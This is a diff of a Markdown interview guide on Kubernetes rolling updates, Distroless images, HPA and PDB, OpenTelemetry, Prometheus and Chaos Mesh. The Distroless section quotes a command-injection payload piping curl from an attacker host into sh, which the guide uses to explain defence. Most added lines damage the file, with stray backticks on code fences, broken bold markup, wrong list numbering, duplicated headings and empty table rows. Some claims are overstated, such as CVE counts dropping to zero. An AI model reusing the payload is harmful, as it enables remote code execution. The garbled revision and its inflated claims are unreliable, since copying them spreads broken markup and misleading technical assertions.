@@ -1,4 +1,5 @@
-[🏠 Back to Home](README.md) | [🌐 Frontend Terms Encyclopedia](frontend_polyglot_technical_terms_master_guide.md) | [⚡ Distributed Systems Scenarios](microservices_distributed_systems_scenarios_master_guide.md) | [🐘 PostgreSQL Scenarios](postgresql_database_internals_scenarios_master_guide.md)
+| [🏠 Back to Home](README.md) | [🌐 Frontend Terms Encyclopedia](frontend_polyglot_technical_terms_master_guide.md) | [⚡ Distributed Systems Scenarios](microservices_distributed_systems_scenarios_master_guide.md) | [🐘 PostgreSQL Scenarios](postgresql_database_internals_scenarios_master_guide.md) |
+| ---------------------------- | ----------------------------------------------------------------------------------- | ---------------------------------------------------------------------------------------------- | ---------------------------------------------------------------------------------- |
 
 # ☁️ Cloud Native, Kubernetes & Observability: 200+ Production Interview Scenarios Master Guide
 
@@ -7,7 +8,7 @@
 [![OpenTelemetry](https://img.shields.io/badge/Observability-OpenTelemetry%20%7C%20Prometheus-orange.svg?style=for-the-badge)](https://opentelemetry.io/)
 [![Level](https://img.shields.io/badge/Tier-1%20Panels-Staff%20%2F%20Principal-red.svg?style=for-the-badge)](https://github.com/)
 
-An exhaustive, battle-tested compilation of **real-world production interview scenarios** covering enterprise Cloud Native engineering, Kubernetes orchestration, and OpenTelemetry observability: **Docker multi-stage Distroless builds, non-root security boundaries, Kubernetes zero-downtime rolling updates & pod termination mechanics (`SIGTERM` + `preStop` hooks), Liveness vs Readiness vs Startup probes, Horizontal Pod Autoscaler (HPA) metrics physics, Pod Disruption Budgets (PDB), OpenTelemetry (OTel) distributed trace propagation, and Prometheus RED/USE metrics**.
+An exhaustive, battle-tested compilation of **real-world production interview scenarios**covering enterprise Cloud Native engineering, Kubernetes orchestration, and OpenTelemetry observability:**Docker multi-stage Distroless builds, non-root security boundaries, Kubernetes zero-downtime rolling updates & pod termination mechanics (`SIGTERM` + `preStop` hooks), Liveness vs Readiness vs Startup probes, Horizontal Pod Autoscaler (HPA) metrics physics, Pod Disruption Budgets (PDB), OpenTelemetry (OTel) distributed trace propagation, and Prometheus RED/USE metrics**.
 
 Every scenario strictly follows the **5-Part Tier-1 Product Engineering Format**:
 1. **Exact Question Asked by Tier-1 Product Panels (with detailed scenario context)**
@@ -32,10 +33,10 @@ Every scenario strictly follows the **5-Part Tier-1 Product Engineering Format**
 ---
 
 # Category 1: Docker Hardening & Multi-Stage Distroless Builds
-
+## Q1: Why should production containers NEVER run as `root`, and how do Multi-Stage Distroless builds eliminate CVE vulnerabilities?
 ### Q1: Why should production containers NEVER run as `root`, and how do Multi-Stage Distroless builds eliminate CVE vulnerabilities?
 - **Scenario Context:** A security audit of a microservices repository discovers Dockerfiles based on `node:18` and `openjdk:17`. Container image sizes exceed 1.2GB each. Scanning with Trivy reveals 480 CVEs (including critical remote code execution vulnerabilities in `curl`, `bash`, and `glibc`). Furthermore, all containers execute with default user UID 0 (`root`).
-- **What the Interviewer Evaluates:** Linux user namespaces, container breakout risks (`cgroups`/`chroot` bypass), attack surface reduction, multi-stage compilation separation, and Google Container Tools **Distroless** base images.
+- **What the Interviewer Evaluates:**Linux user namespaces, container breakout risks (`cgroups`/`chroot` bypass), attack surface reduction, multi-stage compilation separation, and Google Container Tools**Distroless** base images.
 - **Standout Technical Answer:**
   - **The Catastrophic Danger of Running as `root` (UID 0):**
     - Containers share the **host machine's Linux kernel**.
@@ -43,11 +44,12 @@ Every scenario strictly follows the **5-Part Tier-1 Product Engineering Format**
     - The attacker can modify host sysctls, inspect raw memory, or escape container boundaries.
   - **Multi-Stage Build Architecture:**
     1. **Stage 1 (Builder):** Uses full SDK images (`golang`, `node`, `maven`) containing compilers, package managers, and build tools. Compiles the binary or bundles JavaScript assets.
-    2. **Stage 2 (Runtime):** Copies **ONLY the compiled artifacts** into a completely clean, minimal base image. Compilers, package managers (`apt`, `apk`, `npm`), and build dependencies are discarded!
+    2. **Stage 2 (Runtime):**Copies**ONLY the compiled artifacts** into a completely clean, minimal base image. Compilers, package managers (`apt`, `apk`, `npm`), and build dependencies are discarded!
   - **Google Distroless Images (`gcr.io/distroless`):**
     - Contains **ONLY** the application and its minimal runtime dependencies (e.g. Node.js or JVM + libc).
     - Contains **NO package managers (`apt`/`apk`), NO shell (`/bin/sh`, `/bin/bash`), and NO standard utilities (`curl`, `tar`, `ls`)**!
-    - If an attacker injects a command execution payload (e.g. `; curl http://attacker.com | sh`), the attack **fails completely because neither `curl` nor `sh` exists in the container filesystem**!
+| - If an attacker injects a command execution payload (e.g. `; curl http://attacker.com` | sh`), the attack **fails completely because neither `curl` nor `sh` exists in the container filesystem**!` |
+| --------------------------------------------------------------------------------------- | ---------------------------------------------------------------------------------------------------------- |
     - Trivy vulnerability count drops from 480 CVEs down to **ZERO**!
 - **Follow-Up Trap:** *"If a Distroless container has no shell (`/bin/sh`), how do you debug issues inside the pod in production?"*
   - *Winning Answer:* "You use **Kubernetes Ephemeral Debug Containers** (`kubectl debug -it pod-name --image=busybox --target=container-name`)! Kubernetes attaches a temporary debugging container into the pod's shared Linux process namespace (`processNamespaceSharing: true`), allowing administrators to inspect processes without compromising the production container's security posture!"
@@ -60,7 +62,7 @@ Every scenario strictly follows the **5-Part Tier-1 Product Engineering Format**
   3. Verify execution with non-root UID 10001 and zero shell availability.
 
 - **Sample Code:**
-```dockerfile
+```dockerfile`
 # ==========================================
 # STAGE 1: Build & Compilation Environment
 # ==========================================
@@ -103,7 +105,7 @@ CMD ["dist/server.js"]
 ```
 
 - **Sample Input & Output:**
-```text
+```text`
 Building Image:
 Step 1/12 : FROM node:20-alpine AS builder ... [Compiled TypeScript]
 Step 7/12 : FROM gcr.io/distroless/nodejs20-debian12:nonroot
@@ -119,29 +121,29 @@ Execution Result: exec: "/bin/sh": stat /bin/sh: no such file or directory. Atta
 ```
 
 ---
-
+## Q2: Why does a Kubernetes Rolling Update drop HTTP requests with 502 Bad Gateway, and how do `preStop` hooks fix the race condition?
 # Category 2: Kubernetes Zero-Downtime Rolling Updates & Termination
 
-### Q2: Why does a Kubernetes Rolling Update drop HTTP requests with 502 Bad Gateway, and how do `preStop` hooks fix the race condition?
+## Q2: Why does a Kubernetes Rolling Update drop HTTP requests with 502 Bad Gateway, and how do `preStop` hooks fix the race condition?
 - **Scenario Context:** A high-traffic payment API runs in Kubernetes behind an AWS Ingress controller. During every CI/CD deployment, the team notices a brief 5-second spike of `HTTP 502 Bad Gateway` errors. The deployment uses standard `RollingUpdate` with `readinessGates`. Developers cannot understand why requests are dropped when the replacement pods are already healthy.
 - **What the Interviewer Evaluates:** Asynchronous Kubernetes control plane propagation, kube-apiserver $\to$ EndpointSlice $\to$ kube-proxy $\to$ node `iptables`/IPVS rules propagation delay, `SIGTERM` kernel signal timing, and graceful socket connection draining.
 - **Standout Technical Answer:**
   - **The Kubernetes Pod Deletion Race Condition:**
     - When a pod is replaced during a rolling update, two actions occur **in parallel asynchronously**:
-      1. **Endpoint Deregistration:** `kube-apiserver` marks the pod as `Terminating` and updates the `EndpointSlice`. Kube-proxy on every cluster node receives the update and modifies local Linux `iptables`/IPVS rules to stop forwarding traffic. **This takes 2 to 5 seconds across the cluster**!
-      2. **Pod Termination:** Kubelet simultaneously sends a **`SIGTERM` signal** directly to the container process.
+      1. **Endpoint Deregistration:**`kube-apiserver` marks the pod as `Terminating` and updates the `EndpointSlice`. Kube-proxy on every cluster node receives the update and modifies local Linux `iptables`/IPVS rules to stop forwarding traffic.**This takes 2 to 5 seconds across the cluster**!
+      2. **Pod Termination:**Kubelet simultaneously sends a**`SIGTERM` signal** directly to the container process.
     - **The Fatal Collision:**
       - If the application receives `SIGTERM` and shuts down immediately (or closes its HTTP listener), **it stops accepting traffic BEFORE kube-proxy has finished updating iptables across all nodes**!
       - Ingress load balancers continue routing in-flight user requests to the shutting-down pod for the next 3 seconds $\to$ **`502 Bad Gateway / Connection Refused`**!
   - **The Solution: The `preStop` Sleep Hook & Graceful Draining:**
     1. **Add a `preStop` sleep hook in the Pod spec:**
-       ```yaml
+       ```yaml`
        lifecycle:
          preStop:
            exec:
              command: ["/bin/sleep", "15"]
        ```
-    2. **The New Zero-Downtime Timeline:**
+    1. **The New Zero-Downtime Timeline:**
        - Pod is marked `Terminating`.
        - Kubelet executes the `preStop` hook: **the container sleeps for 15 seconds**.
        - During those 15 seconds, the container **continues serving existing HTTP traffic normally**!
@@ -150,9 +152,9 @@ Execution Result: exec: "/bin/sh": stat /bin/sh: no such file or directory. Atta
        - After 15 seconds, Kubelet sends `SIGTERM`.
        - The application finishes draining any active long-running requests and terminates cleanly with **ZERO dropped requests**!
 - **Follow-Up Trap:** *"Why must `terminationGracePeriodSeconds` be set larger than the `preStop` sleep duration?"*
-  - *Winning Answer:* "Because `terminationGracePeriodSeconds` (default: 30s) is the **TOTAL maximum time Kubelet waits** for both the `preStop` hook AND application `SIGTERM` shutdown combined! If `preStop` sleeps for 15s and your app needs 20s to drain database transactions (35s total), Kubelet will send **`SIGKILL` (force kill)** at second 30, terminating transactions midway! Set `terminationGracePeriodSeconds: 45` or higher!"
+  - *Winning Answer:* "Because `terminationGracePeriodSeconds` (default: 30s) is the **TOTAL maximum time Kubelet waits**for both the `preStop` hook AND application `SIGTERM` shutdown combined! If `preStop` sleeps for 15s and your app needs 20s to drain database transactions (35s total), Kubelet will send**`SIGKILL` (force kill)** at second 30, terminating transactions midway! Set `terminationGracePeriodSeconds: 45` or higher!"
 
-#### Production Code Example - Q2: Zero-Downtime Pod Lifecycle Spec & Graceful Node.js Drain
+### Production Code Example - Q2: Zero-Downtime Pod Lifecycle Spec & Graceful Node.js Drain
 
 - **Execution Steps:**
   1. Implement `preStop` hook in Kubernetes deployment YAML.
@@ -160,7 +162,7 @@ Execution Result: exec: "/bin/sh": stat /bin/sh: no such file or directory. Atta
   3. Validate continuous 200 OK responses during pod rollout under heavy load.
 
 - **Sample Code:**
-```yaml
+```yaml`
 # deployment.yaml
 apiVersion: apps/v1
 kind: Deployment
@@ -194,7 +196,7 @@ spec:
             periodSeconds: 3
 ```
 
-```typescript
+```typescript`
 // server.ts (Graceful Shutdown Handler)
 import http from 'http';
 import app from './app';
@@ -222,7 +224,7 @@ process.on('SIGTERM', () => {
 ```
 
 - **Sample Input & Output:**
-```text
+```text`
 Continuous load test: 2,000 req/s during deployment rollout:
 Rolling update triggered: kubectl set image deployment/payment-service payment-api=v2.0.0
 
@@ -241,10 +243,10 @@ Zero dropped packets, zero user disruption.
 ```
 
 ---
-
+## Q3: How does the Horizontal Pod Autoscaler (HPA) calculate desired replicas, and why is a Pod Disruption Budget (PDB) mandatory during node drains?
 # Category 3: Autoscaling Physics: HPA & Pod Disruption Budgets
 
-### Q3: How does the Horizontal Pod Autoscaler (HPA) calculate desired replicas, and why is a Pod Disruption Budget (PDB) mandatory during node drains?
+## Q3: How does the Horizontal Pod Autoscaler (HPA) calculate desired replicas, and why is a Pod Disruption Budget (PDB) mandatory during node drains?
 - **Scenario Context:** An enterprise cluster runs an order processing deployment on AWS EKS. During a Kubernetes worker node upgrade (`kubectl drain node`), the cluster administrator drains a node hosting 4 out of 5 pods of the order deployment. Because the pods terminate simultaneously, the 1 remaining pod is crushed by traffic, causing a platform-wide outage.
 - **What the Interviewer Evaluates:** HPA mathematical control algorithm, metrics evaluation window, stabilization windows (`scaleDown`/`scaleUp`), and Pod Disruption Budget (`minAvailable` / `maxUnavailable`) eviction blockers.
 - **Standout Technical Answer:**
@@ -260,7 +262,7 @@ Zero dropped packets, zero user disruption.
     - **Voluntary Disruptions:** Node drains, cluster upgrades, autoscaling scale-down.
     - Without a PDB, `kubectl drain` will evict **ALL pods on a node simultaneously**!
     - **How PDB Protects Availability:**
-      ```yaml
+      ```yaml`
       apiVersion: policy/v1
       kind: PodDisruptionBudget
       metadata:
@@ -274,9 +276,9 @@ Zero dropped packets, zero user disruption.
       - When an admin or cluster autoscaler executes `kubectl drain node-1`, the Kubernetes eviction API checks the PDB.
       - If evicting the pod would cause available replicas to drop below 80%, **the eviction is blocked and rejected with `429 Too Many Requests` until new pods are running elsewhere**!
 - **Follow-Up Trap:** *"Can a Pod Disruption Budget prevent an Involuntary Disruption, such as a physical hardware node crash or AWS EC2 kernel panic?"*
-  - *Winning Answer:* "No! PDBs **ONLY govern Voluntary Disruptions** initiated through the Kubernetes API (`drain`, rollout, auto-upgrade). If a physical data center cuts power or an EC2 instance experiences a kernel panic, the pod is destroyed immediately. Protection against involuntary failures requires running multiple replicas spread across independent **Availability Zones using `topologySpreadConstraints`**!"
+  - *Winning Answer:* "No! PDBs **ONLY govern Voluntary Disruptions**initiated through the Kubernetes API (`drain`, rollout, auto-upgrade). If a physical data center cuts power or an EC2 instance experiences a kernel panic, the pod is destroyed immediately. Protection against involuntary failures requires running multiple replicas spread across independent**Availability Zones using `topologySpreadConstraints`**!"
 
-#### Production Code Example - Q3: Hardened HPA & PDB Deployment Specification
+### Production Code Example - Q3: Hardened HPA & PDB Deployment Specification
 
 - **Execution Steps:**
   1. Define HPA with custom metric target and scale-down stabilization window.
@@ -284,7 +286,7 @@ Zero dropped packets, zero user disruption.
   3. Validate eviction blocking during simulated node maintenance drain.
 
 - **Sample Code:**
-```yaml
+```yaml`
 # hpa-and-pdb.yaml
 apiVersion: autoscaling/v2
 kind: HorizontalPodAutoscaler
@@ -324,7 +326,7 @@ spec:
 ```
 
 - **Sample Input & Output:**
-```text
+```text`
 Administrator initiates node upgrade: kubectl drain ip-10-0-1-42.ec2.internal --delete-emptydir-data
 
 Eviction API Evaluation:
@@ -341,10 +343,10 @@ Service availability throughout cluster upgrade: 100.0%.
 ```
 
 ---
-
+## Q4: How does the OpenTelemetry (OTel) Collector propagate W3C Trace Context, and how do Batch Span Processors prevent application latency degradation?
 # Category 4: OpenTelemetry Distributed Tracing & Context Propagation
 
-### Q4: How does the OpenTelemetry (OTel) Collector propagate W3C Trace Context, and how do Batch Span Processors prevent application latency degradation?
+## Q4: How does the OpenTelemetry (OTel) Collector propagate W3C Trace Context, and how do Batch Span Processors prevent application latency degradation?
 - **Scenario Context:** A distributed system generates 200,000 Spans per second across 80 microservices. An engineer configures the OpenTelemetry Java Agent to export traces directly to a remote Jaeger/Tempo backend using a `SimpleSpanProcessor`. Microservice P99 latency jumps from 8ms to 85ms because the application blocks on every network export call!
 - **What the Interviewer Evaluates:** OpenTelemetry architecture (API vs SDK vs Collector), `SimpleSpanProcessor` vs `BatchSpanProcessor`, non-blocking in-memory circular ring buffers (LMAX Disruptor), and OTel Collector tail-based sampling.
 - **Standout Technical Answer:**
@@ -360,12 +362,12 @@ Service availability throughout cluster upgrade: 100.0%.
     - Microservices should **NEVER export directly to cloud backends** (Datadog, Honeycomb, Tempo).
     - Microservices export locally to an **OTel Collector DaemonSet** running on `localhost:4317` over gRPC.
     - **Collector Responsibilities:**
-      1. **Tail-Based Sampling:** Wait until the entire distributed trace completes across all services. If the trace had an error (`status = ERROR`) or took $>2\text{s}$, retain 100% of it; if it was a normal 200 OK request, sample only 1% to save millions in storage costs!
-      2. **PII Masking:** Scrub credit cards, passwords, and tokens before egress.
+      4. **Tail-Based Sampling:** Wait until the entire distributed trace completes across all services. If the trace had an error (`status = ERROR`) or took $>2\text{s}$, retain 100% of it; if it was a normal 200 OK request, sample only 1% to save millions in storage costs!
+      5. **PII Masking:** Scrub credit cards, passwords, and tokens before egress.
 - **Follow-Up Trap:** *"What is the OpenTelemetry Baggage API, and how does it differ from Span Attributes?"*
-  - *Winning Answer:** "Span Attributes are local to a **single Span** and are NOT propagated downstream. **Baggage** consists of key-value pairs stored in the W3C `baggage` HTTP header that are **propagated across the entire distributed network call chain** (e.g. passing `tenant_id` or `user_tier: enterprise` through 10 microservices down to the database)!"
+  - *Winning Answer:**"Span Attributes are local to a**single Span**and are NOT propagated downstream.**Baggage**consists of key-value pairs stored in the W3C `baggage` HTTP header that are**propagated across the entire distributed network call chain** (e.g. passing `tenant_id` or `user_tier: enterprise` through 10 microservices down to the database)!"**
 
-#### Production Code Example - Q4: Asynchronous OpenTelemetry Tracing with BatchSpanProcessor
+### Production Code Example - Q4: Asynchronous OpenTelemetry Tracing with BatchSpanProcessor
 
 - **Execution Steps:**
   1. Initialize OpenTelemetry SDK with `BatchSpanProcessor` and OTLP gRPC exporter.
@@ -373,7 +375,7 @@ Service availability throughout cluster upgrade: 100.0%.
   3. Validate sub-microsecond non-blocking Span recording and automated batch flushing.
 
 - **Sample Code:**
-```typescript
+```typescript`
 // telemetry/tracer.ts
 import { NodeSDK } from '@opentelemetry/sdk-node';
 import { OTLPTraceExporter } from '@opentelemetry/exporter-trace-otlp-grpc';
@@ -422,7 +424,7 @@ export async function processPaymentWithTracing(orderId: string, amount: number)
 ```
 
 - **Sample Input & Output:**
-```text
+```text`
 Executing processPaymentWithTracing("ORD-902", 750.00):
 Root Span 'processPayment' created: TraceId = 4bf92f3577b34da6a3ce929d0e0e4736
 Child Span 'authorizeCard' created: SpanId  = 00f067aa0ba902b7
@@ -435,10 +437,10 @@ Application threads experienced ZERO blocking or latency impact.
 ```
 
 ---
-
+## Q5: How do you implement the RED Method in Prometheus, and why must High Cardinality labels be prevented at all costs?
 # Category 5: Prometheus RED Metrics & Structured Log Correlation
 
-### Q5: How do you implement the RED Method in Prometheus, and why must High Cardinality labels be prevented at all costs?
+## Q5: How do you implement the RED Method in Prometheus, and why must High Cardinality labels be prevented at all costs?
 - **Scenario Context:** A devops team introduces Prometheus metrics to an API gateway. A developer creates a metric:
   `http_requests_total{path="/users/{id}", user_id="12345"}`.
   Over 48 hours, Prometheus memory usage climbs from 2GB to 64GB, throwing `OutOfMemoryKilled`. PromQL queries lock up the monitoring dashboard, rendering production monitoring completely blind.
@@ -462,7 +464,7 @@ Application threads experienced ZERO blocking or latency impact.
 - **Follow-Up Trap:** *"Why should you use exponential histogram buckets rather than linear buckets for request duration metrics?"*
   - *Winning Answer:* "HTTP latencies are not normally distributed; they follow a long-tailed log-normal distribution ($1\text{ms}, 5\text{ms}, 20\text{ms}, 100\text{ms}, 2\text{s}, 10\text{s}$). Linear buckets (e.g. 10ms, 20ms, 30ms) waste bucket memory on narrow low ranges and provide zero granularity on critical P99 latency spikes! Exponential buckets (`0.005, 0.01, 0.025, 0.05, 0.1, 0.25, 0.5, 1, 2.5, 5, 10`) capture both sub-millisecond fast-paths and long-tail outliers accurately!"
 
-#### Production Code Example - Q5: RED Method Prometheus Metrics Collector
+### Production Code Example - Q5: RED Method Prometheus Metrics Collector
 
 - **Execution Steps:**
   1. Define bounded-cardinality Prometheus Counter and Histogram.
@@ -470,7 +472,7 @@ Application threads experienced ZERO blocking or latency impact.
   3. Emit standard RED metrics and log correlated Trace ID in structured JSON.
 
 - **Sample Code:**
-```typescript
+```typescript`
 // metrics/prometheus-red.ts
 import { Counter, Histogram, Registry } from 'prom-client';
 
@@ -525,7 +527,7 @@ export function redMetricsMiddleware(req: any, res: any, next: any) {
 ```
 
 - **Sample Input & Output:**
-```text
+```text`
 10,000 requests hit /users/101, /users/102, /users/103:
 Route normalized to: /users/:id
 Prometheus TSDB Series created: EXACTLY 1 series (http_requests_total{method="GET", route="/users/:id", status_code="200"}).
@@ -536,26 +538,26 @@ Structured JSON Log emitted to stdout:
 ```
 
 ---
-
+## Q6: How do you design Chaos Engineering experiments using Chaos Mesh / Gremlin to prove system resilience against network partitions and DNS latency?
 # Category 6: Chaos Engineering & Production Fault Injection
 
-### Q6: How do you design Chaos Engineering experiments using Chaos Mesh / Gremlin to prove system resilience against network partitions and DNS latency?
+## Q6: How do you design Chaos Engineering experiments using Chaos Mesh / Gremlin to prove system resilience against network partitions and DNS latency?
 - **Scenario Context:** An enterprise claims their checkout system is resilient because they deployed Resilience4j circuit breakers and multi-region read replicas. During an unannounced Chaos GameDay, the SRE team injects a 500ms network delay on the internal CoreDNS service. All microservices fail within 90 seconds because internal connection timeouts were set to 30 seconds, causing thread pools across all pods to freeze simultaneously.
 - **What the Interviewer Evaluates:** Chaos Engineering principles (Steady State hypothesis, blast radius control, automated rollback), Linux traffic control (`tc` netem), DNS packet drops, and verification of fail-fast circuit tripping.
 - **Standout Technical Answer:**
   - **The 4 Steps of a Scientific Chaos Experiment:**
     1. **Define Steady State:** Measure normal business baseline (e.g. Checkout P99 latency $<50\text{ms}$, Order error rate $<0.01\%$).
     2. **Hypothesize Resilience:** *"If we inject 800ms latency into the Inventory database, the Circuit Breaker will trip within 2 seconds, serving cached inventory with 0% 5xx errors to the user."*
-    3. **Inject Controlled Fault (Blast Radius Control):** Apply fault to only **10% of traffic or a single canary pod** using Chaos Mesh CRDs.
-    4. **Evaluate & Automate Rollback:** If the error rate exceeds the emergency stop condition ($>1\%$), **immediately terminate the experiment automatically**!
+    3. **Inject Controlled Fault (Blast Radius Control):**Apply fault to only**10% of traffic or a single canary pod** using Chaos Mesh CRDs.
+    4. **Evaluate & Automate Rollback:**If the error rate exceeds the emergency stop condition ($>1\%$),**immediately terminate the experiment automatically**!
   - **Linux Kernel Network Fault Injection (`tc netem`):**
     - Chaos Mesh does not modify application code. It injects faults directly into the **Linux kernel network queueing discipline (qdisc)** inside the target pod's network namespace:
       `tc qdisc add dev eth0 root netem delay 500ms 50ms distribution normal`
     - Tests the true reality of operating system socket read/write timeouts!
 - **Follow-Up Trap:** *"Why should Chaos experiments run in Production rather than only in Staging?"*
-  - *Winning Answer:** "Because Staging never matches Production reality! Staging lacks real user traffic distributions, third-party network jitter, multi-tenant database connection pool contention, and real cache hit ratios. Running chaos in production with small, strictly contained blast radiuses is the ONLY way to discover latent architectural failure modes before real outages hit!"
+  - *Winning Answer:** "Because Staging never matches Production reality! Staging lacks real user traffic distributions, third-party network jitter, multi-tenant database connection pool contention, and real cache hit ratios. Running chaos in production with small, strictly contained blast radiuses is the ONLY way to discover latent architectural failure modes before real outages hit!"**
 
-#### Production Code Example - Q6: Chaos Mesh Network Delay Experiment Custom Resource (CRD)
+### Production Code Example - Q6: Chaos Mesh Network Delay Experiment Custom Resource (CRD)
 
 - **Execution Steps:**
   1. Define Chaos Mesh NetworkChaos CRD targeting 500ms packet latency on inventory service.
@@ -563,7 +565,7 @@ Structured JSON Log emitted to stdout:
   3. Validate circuit breaker fail-fast tripping and metrics dashboard response.
 
 - **Sample Code:**
-```yaml
+```yaml`
 # chaos-network-delay.yaml
 apiVersion: chaos-mesh.org/v1alpha1
 kind: NetworkChaos
@@ -594,7 +596,7 @@ spec:
 ```
 
 - **Sample Input & Output:**
-```text
+```text`
 Applying Chaos Experiment: kubectl apply -f chaos-network-delay.yaml
 [CHAOS-MESH] NetworkChaos injected: 800ms latency applied to 20% of Inventory pods.
 
@@ -633,16 +635,20 @@ Chaos experiment confirmed architectural resilience hypothesis.
 
 ## ⚖️ Production Cloud & Kubernetes Diagnostic Matrix
 
-| Engineering Symptom | Root Cause Mechanics | Production Remedy / Invariant |
-| :--- | :--- | :--- |
-| **502 Bad Gateway during pod rolling update** | App stopped listening before iptables removed pod IP | Add `preStop: sleep 15` hook + graceful socket drain |
-| **Container compromised; host compromised** | Container process running as UID 0 (`root`) | Enforce `USER nonroot` + Google Distroless base images |
-| **Prometheus OOM-Killed death spiral** | High-cardinality label (`user_id`, raw URL) in metric | Strip high-cardinality labels; parameterize routes |
-| **All pods killed during node maintenance drain**| Missing Pod Disruption Budget (PDB) | Deploy `PodDisruptionBudget` with `minAvailable: 80%` |
-| **Tracing network calls blocking business threads**| Using synchronous `SimpleSpanProcessor` in OTel | Migrate to `BatchSpanProcessor` with ring buffer queue |
-| **Containers killed immediately during shutdown** | `terminationGracePeriod` shorter than app drain | Set `terminationGracePeriodSeconds` to 45s - 60s |
-| **All pods scheduled on a single node** | Missing topology spread rules | Configure `topologySpreadConstraints` across AZs |
+| Engineering Symptom                                 | Root Cause Mechanics                                  | Production Remedy / Invariant                          |
+| :-------------------------------------------------- | :---------------------------------------------------- | :----------------------------------------------------- |
+| **502 Bad Gateway during pod rolling update**       | App stopped listening before iptables removed pod IP  | Add `preStop: sleep 15` hook + graceful socket drain   |
+| **Container compromised; host compromised**         | Container process running as UID 0 (`root`)           | Enforce `USER nonroot` + Google Distroless base images |
+| **Prometheus OOM-Killed death spiral**              | High-cardinality label (`user_id`, raw URL) in metric | Strip high-cardinality labels; parameterize routes     |
+| **All pods killed during node maintenance drain**   | Missing Pod Disruption Budget (PDB)                   | Deploy `PodDisruptionBudget` with `minAvailable: 80%`  |
+| **Tracing network calls blocking business threads** | Using synchronous `SimpleSpanProcessor` in OTel       | Migrate to `BatchSpanProcessor` with ring buffer queue |
+| **Containers killed immediately during shutdown**   | `terminationGracePeriod` shorter than app drain       | Set `terminationGracePeriodSeconds` to 45s - 60s       |
+| **All pods scheduled on a single node**             | Missing topology spread rules                         | Configure `topologySpreadConstraints` across AZs       |
 
+| --- | --- | --- | --- |
+| --- | --- | --- | --- |
 ---
 
-[🏠 Back to Home](README.md) | [🌐 Frontend Terms Encyclopedia](frontend_polyglot_technical_terms_master_guide.md) | [⚡ Distributed Systems Scenarios](microservices_distributed_systems_scenarios_master_guide.md) | [🐘 PostgreSQL Scenarios](postgresql_database_internals_scenarios_master_guide.md)
+| ---------------------------- | ----------------------------------------------------------------------------------- | ---------------------------------------------------------------------------------------------- | ---------------------------------------------------------------------------------- |
+| --- | --- | --- | --- |
+| [🏠 Back to Home](README.md) | [🌐 Frontend Terms Encyclopedia](frontend_polyglot_technical_terms_master_guide.md) | [⚡ Distributed Systems Scenarios](microservices_distributed_systems_scenarios_master_guide.md) | [🐘 PostgreSQL Scenarios](postgresql_database_internals_scenarios_master_guide.md) |
